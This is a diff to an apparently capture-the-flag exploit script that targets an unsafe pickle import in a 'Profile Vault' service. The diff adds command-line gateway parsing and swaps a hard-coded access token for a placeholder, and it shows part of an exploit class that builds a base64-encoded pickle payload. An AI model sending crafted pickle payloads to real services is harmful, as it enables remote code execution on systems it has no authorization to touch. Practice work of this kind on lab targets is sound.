@@ -1,10 +1,12 @@
+import argparse
 import base64
 import json
 import pickle
+from urllib.parse import parse_qsl, urlparse
 
 import requests
 
-GATEWAY = "gateway.sanchoi.iahn.hanoi.vn:30038?fctftoken=eyJleHAiOjE3NzU4Nzc5MjgsInJvdXRlIjoidGVhbS0xMC0xNy1wcm9maWxlLXZhdWx0LTE3NzU4NzYxMjAifQ.6Bwg3h-0QpW7ovnpEXw-g8J3WWkdWy_0vcIvPkSjZl0"
+DEFAULT_GATEWAY = "gateway.sanchoi.iahn.hanoi.vn:30038?fctftoken=<replace-me>"
 
 
 class Exploit:
@@ -21,15 +23,32 @@ def build_blob():
     return base64.b64encode(payload).decode()
 
 
+def parse_gateway(gateway):
+    parsed = urlparse("http://" + gateway)
+    base_url = f"{parsed.scheme}://{parsed.netloc}"
+    query = dict(parse_qsl(parsed.query, keep_blank_values=True))
+    token = query.get("fctftoken")
+    if not token:
+        raise SystemExit("Gateway is missing fctftoken")
+    return base_url, token
+
+
 def main():
-    host, token = GATEWAY.split("?", 1)
-    base_url = f"http://{host}"
+    parser = argparse.ArgumentParser(description="Exploit unsafe pickle import in Profile Vault.")
+    parser.add_argument(
+        "--gateway",
+        default=DEFAULT_GATEWAY,
+        help="Gateway URL in the form host:port?fctftoken=...",
+    )
+    args = parser.parse_args()
+
+    base_url, token = parse_gateway(args.gateway)
 
     session = requests.Session()
     session.trust_env = False
 
     # Prime the session so the gateway sets FCTF_Auth_Token for the routed app.
-    bootstrap = session.get(f"{base_url}/?{token}", allow_redirects=False, timeout=10)
+    bootstrap = session.get(f"{base_url}/?fctftoken={token}", allow_redirects=False, timeout=10)
     if bootstrap.status_code != 302:
         raise SystemExit(
             f"Gateway bootstrap failed: HTTP {bootstrap.status_code}\n{bootstrap.text}"
